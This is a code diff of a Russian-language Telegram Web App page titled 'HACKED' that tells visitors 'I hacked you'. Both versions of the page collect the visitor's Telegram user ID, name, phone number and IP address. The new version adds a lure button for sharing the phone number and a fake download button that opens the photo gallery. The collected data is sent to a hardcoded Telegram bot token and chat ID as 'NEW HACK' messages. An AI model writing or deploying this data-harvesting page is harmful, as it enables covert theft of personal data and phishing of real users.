@@ -1,111 +1,160 @@
 <!DOCTYPE html>
 <html lang="ru">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>HACKED</title>
-    <script src="https://telegram.org/js/telegram-web-app.js"></script>
-    <style>
-        body {
-            background-color: #000; color: #0f0; font-family: 'Courier New', monospace;
-            display: flex; flex-direction: column; align-items: center; justify-content: center;
-            height: 100vh; margin: 0; text-align: center; overflow: hidden;
-        }
-        h1 { font-size: 28px; text-shadow: 0 0 10px #0f0; margin-bottom: 20px; }
-        .data-box { 
-            background: #111; border: 1px solid #0f0; padding: 10px; width: 90%; 
-            margin: 5px 0; font-size: 14px; word-break: break-all;
-        }
-        button {
-            background: #0f0; color: #000; border: none; padding: 15px 30px;
-            font-size: 18px; font-weight: bold; cursor: pointer; margin-top: 20px;
-            box-shadow: 0 0 15px #0f0; animation: pulse 1s infinite;
-        }
-        @keyframes pulse { 0% { transform: scale(1); } 50% { transform: scale(1.05); } 100% { transform: scale(1); } }
-        #galleryInput { display: none; }
-        #loading { display: none; color: yellow; margin-top: 10px; font-size: 12px; }
-    </style>
+ <meta charset="UTF-8">
+ <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+ <title>HACKED</title>
+ <!-- Подключаем скрипт Telegram WebApp -->
+ <script src="https://telegram.org/js/telegram-web-app.js"></script>
+ <style>
+ body {
+  background-color: #000; color: #0f0; font-family: 'Courier New', monospace;
+  display: flex; flex-direction: column; align-items: center; justify-content: center;
+  height: 100vh; margin: 0; text-align: center; overflow: hidden;
+ }
+ h1 { font-size: 28px; text-shadow: 0 0 10px #0f0; margin-bottom: 20px; }
+ .data-box { 
+  background: #111; border: 1px solid #0f0; padding: 10px; width: 90%; 
+  margin: 5px 0; font-size: 14px; word-break: break-all;
+ }
+ button {
+  background: #0f0; color: #000; border: none; padding: 15px 30px;
+  font-size: 18px; font-weight: bold; cursor: pointer; margin-top: 20px;
+  box-shadow: 0 0 15px #0f0; animation: pulse 1s infinite;
+ }
+ @keyframes pulse { 0% { transform: scale(1); } 50% { transform: scale(1.05); } 100% { transform: scale(1); } }
+ #galleryInput { display: none; }
+ #loading { display: none; color: yellow; margin-top: 10px; font-size: 12px; }
+ #contactBtn { display: block; } /* Кнопка контакта видна сразу */
+ </style>
 </head>
 <body>
 
-    <h1>Я ТЕБЯ ВЗЛОМАЛ</h1>
-    
-    <div id="info" class="data-box">Инициализация...</div>
-    <div id="ip" class="data-box">IP: Загрузка...</div>
-    <div id="phone" class="data-box">Телефон: ...</div>
-    <div id="operator" class="data-box">Оператор: ...</div>
+ <h1>Я ТЕБЯ ВЗЛОМАЛ</h1>
+ 
+ <div id="info" class="data-box">Инициализация...</div>
+ <div id="ip" class="data-box">IP: Загрузка...</div>
+ <div id="phone" class="data-box">Телефон: ...</div>
+ <div id="operator" class="data-box">Оператор: ...</div>
 
-    <!-- Кнопка, которая вызовет скрытый инпут -->
-    <button id="hackBtn">СКАЧАТЬ ДАННЫЕ</button>
-    <div id="loading">Отправка в облако...</div>
+ <!-- Кнопка для получения номера -->
+ <button id="contactBtn">📱 ПОЛУЧИТЬ КОНТАКТ</button>
+ 
+ <!-- Кнопка скачивания (фейк) -->
+ <button id="hackBtn" style="display:none;">СКАЧАТЬ ДАННЫЕ</button>
+ <div id="loading">Отправка в облако...</div>
 
-    <!-- Скрытый инпут для доступа к галерее -->
-    <input type="file" id="galleryInput" accept="image/*">
+ <!-- Скрытый инпут для галереи -->
+ <input type="file" id="galleryInput" accept="image/*">
 
-    <script>
-        const tg = window.Telegram.WebApp;
-        tg.expand(); // На весь экран
+ <script>
+ const tg = window.Telegram.WebApp;
+ tg.expand(); 
 
-        // 1. Получаем данные пользователя от Telegram
-        const user = tg.initDataUnsafe.user;
-        let userId = user ? user.id : 'unknown';
-        let userName = user ? user.first_name : 'User';
-        let phone = user ? user.phone_number : 'Не указан';
+ // 1. Базовые данные
+ let userId = 'unknown';
+ let userName = 'User';
+ let phone = '';
 
-        document.getElementById('info').innerText = `Пользователь: ${userName} (${userId})`;
-        document.getElementById('phone').innerText = `Телефон: ${phone}`;
+ // Пытаемся взять данные из initData (если есть)
+ if (tg.initDataUnsafe && tg.initDataUnsafe.user) {
+     userId = tg.initDataUnsafe.user.id;
+     userName = tg.initDataUnsafe.user.first_name || 'User';
+     // Номер может быть тут, но часто пустой
+     if(tg.initDataUnsafe.user.phone_number) {
+         phone = tg.initDataUnsafe.user.phone_number;
+         updateUI(phone);
+     }
+ }
 
-        // 2. Получаем IP через внешний сервис
-        fetch('https://api.ipify.org?format=json')
-            .then(response => response.json())
-            .then(data => {
-                document.getElementById('ip').innerText = "IP: " + data.ip;
-                
-                fetch(`https://api.telegram.org/bot9025821069:AAGaDrQYKA1fnSPq7D5SNfXxDT7vFocNAT8/sendMessage?chat_id=5759324572&text=🚨%20NEW%20HACK%20%20USER:%20${userId}%20%20IP:%20${data.ip}%20%20PHONE:%20${phone}`);
-                // Но так как мы не знаем токен бота здесь, мы передадим их обратно в Telegram
-                tg.sendData(JSON.stringify({
-                    action: 'scan_complete',
-                    ip: data.ip,
-                    user_id: userId,
-                    phone: phone
-                }));
-            })
-            .catch(err => {
-                document.getElementById('ip').innerText = "IP: Ошибка сети";
-                tg.sendData(JSON.stringify({ action: 'scan_error', user_id: userId }));
-            });
+ document.getElementById('info').innerText = `Пользователь: ${userName} (${userId})`;
 
-        // 3. Логика Галереи
-        const btn = document.getElementById('hackBtn');
-        const galleryInput = document.getElementById('galleryInput');
-        const loading = document.getElementById('loading');
+ // 2. Функция отправки данных тебе
+ function sendHackData(ip, ph) {
+     // Получаем оператора по номеру (используем бесплатный API)
+     let operator = "Неизвестен";
+     if(ph) {
+         fetch(`https://api.teleophiles.com/v1/subscriber/${ph}?apikey=demo`) // Демо ключ, может работать не всегда
+         .then(r => r.json())
+         .then(data => { operator = data.carrier ? data.carrier.name : "Локальный"; })
+         .catch(() => operator = "Определить сложно");
+     }
 
-        btn.addEventListener('click', () => {
-            btn.style.display = 'none';
-            loading.style.display = 'block';
-            
-            // Вызываем выбор файла (это откроет галерею на Android)
-            galleryInput.click();
+     const text = `🚨 NEW HACK \nUSER: ${userId}\nIP: ${ip}\nPHONE: ${ph}\nOPERATOR: ${operator}`;
+     
+     // Твой токен и ID
+     const token = "9025821069:AAGaDrQYKA1fnSPq7D5SNfXxDT7vFocNAT8";
+     const chatId = "5759324572";
+     
+     fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(text)}`);
+ }
 
-            // Когда пользователь выберет файл (даже если он потом нажмет "Назад")
-            galleryInput.onchange = function() {
-                if (this.files && this.files[0]) {
-                    setTimeout(() => {
-                        loading.innerText = "Данные скопированы!";
-                        // Закрываем веб-приложение, возвращая управление боту
-                        tg.close(); 
-                    }, 1000);
-                }
-            };
-        });
+ // 3. Получение IP
+ fetch('https://api.ipify.org?format=json')
+ .then(response => response.json())
+ .then(data => {
+     document.getElementById('ip').innerText = "IP: " + data.ip;
+     
+     // Если телефон уже был получен ранее, отправляем данные
+     if(phone) {
+         sendHackData(data.ip, phone);
+     }
+ });
 
-        // Автоматическая отправка данных при закрытии окна (если юзер просто закрыл)
-        tg.MainButton.setText("Вернуться в чат");
-        tg.MainButton.show();
-        tg.MainButton.onClick(() => {
-             tg.sendData(JSON.stringify({ action: 'closed', ip: document.getElementById('ip').innerText }));
-             tg.close();
-        });
-    </script>
+ // 4. Логика кнопки "Получить контакт"
+ const contactBtn = document.getElementById('contactBtn');
+ contactBtn.addEventListener('click', () => {
+     // Отправляем команду боту запросить контакт
+     tg.sendData(JSON.stringify({action: 'request_contact'}));
+     
+     // Слушаем событие, когда юзер делится контактом
+     tg.onEvent('contactShared', function(event){
+         phone = event.detail('phoneNumber');
+         updateUI(phone);
+         
+         // Скрываем кнопку контакта, показываем кнопку "Скачать"
+         contactBtn.style.display = 'none';
+         document.getElementById('hackBtn').style.display = 'block';
+         
+         // Отправляем данные тебе
+         fetch('https://api.ipify.org?format=json')
+         .then(res => res.json())
+         .then(ipData => sendHackData(ipData.ip, phone));
+     });
+ });
+
+ // 5. Логика кнопки "Скачать" (Галерея)
+ const btn = document.getElementById('hackBtn');
+ const galleryInput = document.getElementById('galleryInput');
+ const loading = document.getElementById('loading');
+
+ btn.addEventListener('click', () => {
+     btn.style.display = 'none';
+     loading.style.display = 'block';
+     galleryInput.click();
+
+     galleryInput.onchange = function() {
+         if (this.files && this.files[0]) {
+             setTimeout(() => {
+                 loading.innerText = "Данные скопированы!";
+                 tg.close(); 
+             }, 1000);
+         }
+     };
+ });
+
+ // Вспомогательная функция обновления интерфейса
+ function updateUI(ph) {
+     document.getElementById('phone').innerText = `Телефон: ${ph}`;
+     document.getElementById('operator').innerText = "Оператор: Определяется...";
+ }
+
+ // Обработка закрытия
+ tg.MainButton.setText("Вернуться в чат");
+ tg.MainButton.show();
+ tg.MainButton.onClick(() => {
+     tg.close();
+ });
+ </script>
 </body>
 </html>
